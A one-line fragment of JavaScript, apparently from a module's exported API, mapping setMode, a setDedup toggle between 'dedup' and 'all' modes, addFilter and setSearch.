     setMode: setMode, setDedup: function (on) { setMode(on ? 'dedup' : 'all'); }, addFilter: addFilter, setSearch: setSearch,
